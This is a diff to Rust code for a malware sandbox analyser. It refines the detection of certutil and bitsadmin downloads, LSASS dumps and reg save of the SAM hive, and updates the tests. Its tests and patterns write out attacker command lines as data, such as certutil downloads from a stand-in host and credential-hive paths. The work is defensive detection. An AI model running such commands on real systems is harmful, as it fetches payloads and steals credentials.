@@ -37,12 +37,12 @@ pub(super) fn analyze(
     let mut seen = HashSet::new();
     let scope = process_scope(processes, sample_pid);
 
+    ransomware(&mut findings, &mut seen, file_events);
+    mass_file_changes(&mut findings, &mut seen, etw_events, file_events);
     run_keys(&mut findings, &mut seen, etw_events, registry_changed);
     persistence_entries(&mut findings, &mut seen, persistence);
     office_children(&mut findings, &mut seen, processes, &scope);
     encoded_powershell(&mut findings, &mut seen, processes, &scope);
-    ransomware(&mut findings, &mut seen, file_events);
-    mass_file_changes(&mut findings, &mut seen, etw_events, file_events);
     command_lines(&mut findings, &mut seen, processes, &scope);
     dropped_executables(&mut findings, &mut seen, etw_events);
 
@@ -245,9 +245,11 @@ fn command_lines(
         }
 
         // Ingress tool transfer and BITS jobs.
-        let downloads = (name == "certutil.exe"
-            && (lower.contains("-urlcache") || lower.contains("-verifyctl")))
-            || (name == "bitsadmin.exe" && lower.contains("/transfer"))
+        let certutil_download = name == "certutil.exe"
+            && (has_switch(&lower, "urlcache") || has_switch(&lower, "verifyctl"))
+            && has_url(&lower);
+        let downloads = certutil_download
+            || (name == "bitsadmin.exe" && has_switch(&lower, "transfer"))
             || (is_powershell(&name)
                 && [
                     "downloadstring",
@@ -268,7 +270,8 @@ fn command_lines(
                 detail.clone(),
             );
         }
-        if name == "certutil.exe" && (lower.contains("-decode") || lower.contains("-encode")) {
+        if name == "certutil.exe" && (has_switch(&lower, "decode") || has_switch(&lower, "encode"))
+        {
             push(
                 findings,
                 seen,
@@ -277,7 +280,9 @@ fn command_lines(
                 detail.clone(),
             );
         }
-        if name == "bitsadmin.exe" && (lower.contains("/create") || lower.contains("/addfile")) {
+        if name == "bitsadmin.exe"
+            && (has_switch(&lower, "create") || has_switch(&lower, "addfile"))
+        {
             push(findings, seen, "T1197", "BITS job", detail.clone());
         }
         if name == "wmic.exe" && lower.contains("process call create") {
@@ -291,8 +296,8 @@ fn command_lines(
         }
 
         // Credential access.
-        let lsass_dump = (name == "procdump.exe" || name == "procdump64.exe")
-            && lower.contains("lsass")
+        let lsass_dump = ((name == "procdump.exe" || name == "procdump64.exe")
+            && lower.contains("lsass"))
             || (name == "rundll32.exe"
                 && lower.contains("comsvcs.dll")
                 && lower.contains("minidump"))
@@ -307,19 +312,7 @@ fn command_lines(
                 detail.clone(),
             );
         }
-        if name == "reg.exe"
-            && lower.contains("save")
-            && [
-                "hklm\\sam",
-                "hklm\\security",
-                "hklm\\system",
-                "\\config\\sam",
-                "\\config\\security",
-                "\\config\\system",
-            ]
-            .iter()
-            .any(|hive| lower.contains(hive))
-        {
+        if name == "reg.exe" && reg_save_hive(&lower) {
             push(
                 findings,
                 seen,
@@ -394,6 +387,34 @@ fn command_lines(
 
 fn is_powershell(name: &str) -> bool {
     name == "powershell.exe" || name == "pwsh.exe"
+}
+
+fn has_switch(command: &str, name: &str) -> bool {
+    command.contains(&format!("-{name}")) || command.contains(&format!("/{name}"))
+}
+
+fn has_url(command: &str) -> bool {
+    ["http://", "https://", "ftp://"]
+        .iter()
+        .any(|scheme| command.contains(scheme))
+}
+
+/// `reg save` writes a hive; the subcommand must come before the hive, so
+/// `reg query HKLM\SAM /v Save` is not a dump.
+fn reg_save_hive(command: &str) -> bool {
+    let Some(save) = command.find(" save ") else {
+        return false;
+    };
+    [
+        "hklm\\sam",
+        "hklm\\security",
+        "hklm\\system",
+        "\\config\\sam",
+        "\\config\\security",
+        "\\config\\system",
+    ]
+    .iter()
+    .any(|hive| command.find(hive).is_some_and(|hive| save < hive))
 }
 
 fn dropped_executables(
@@ -835,13 +856,13 @@ mod tests {
                 101,
                 100,
                 "certutil.exe",
-                Some("certutil.exe -urlcache -split -f http://example.test/a.exe a.exe"),
+                Some("certutil.exe /urlcache -split -f http://example.test/a.exe a.exe"),
             ),
             process(
                 102,
                 100,
                 "bitsadmin.exe",
-                Some("bitsadmin.exe /transfer job http://example.test/a.exe C:\\a.exe"),
+                Some("bitsadmin.exe -transfer job http://example.test/a.exe C:\\a.exe"),
             ),
             process(
                 103,
@@ -855,9 +876,9 @@ mod tests {
                 104,
                 100,
                 "certutil.exe",
-                Some("certutil.exe -decode a.b64 a.exe"),
+                Some("certutil.exe /decode a.b64 a.exe"),
             ),
-            process(105, 100, "bitsadmin.exe", Some("bitsadmin.exe /create job")),
+            process(105, 100, "bitsadmin.exe", Some("bitsadmin.exe -create job")),
             process(
                 106,
                 100,
@@ -994,7 +1015,7 @@ mod tests {
             ),
             process(102, 100, "bitsadmin.exe", Some("bitsadmin.exe /list")),
             process(103, 100, "vssadmin.exe", Some("vssadmin.exe list shadows")),
-            process(104, 100, "reg.exe", Some("reg.exe query HKLM\\SAM")),
+            process(104, 100, "reg.exe", Some("reg.exe query HKLM\\SAM /v Save")),
             process(105, 100, "sc.exe", Some("sc.exe query WinDefend")),
             process(106, 100, "wevtutil.exe", Some("wevtutil.exe qe Security")),
             process(
@@ -1008,6 +1029,12 @@ mod tests {
                 100,
                 "powershell.exe",
                 Some("powershell -c \"Set-MpPreference -ExclusionPath C:\\Tools\""),
+            ),
+            process(
+                109,
+                100,
+                "certutil.exe",
+                Some("certutil.exe -urlcache * delete"),
             ),
             process(
                 200,
@@ -1236,10 +1263,17 @@ mod tests {
     }
 
     #[test]
-    fn ransomware_survives_a_full_drop_list() {
+    fn ransomware_survives_a_full_event_list() {
         let mut events: Vec<SandboxEtwEvent> = (0..60)
             .map(|index| etw("file-create", 5, &format!("C:\\Sandbox\\drop{index}.exe")))
             .collect();
+        events.extend((0..60).map(|index| {
+            etw(
+                "registry-set",
+                5,
+                &format!("HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\VCD{index}"),
+            )
+        }));
         events.extend(
             (0..30).map(|index| etw("file-delete", 5, &format!("C:\\Users\\a\\gone{index}.dat"))),
         );
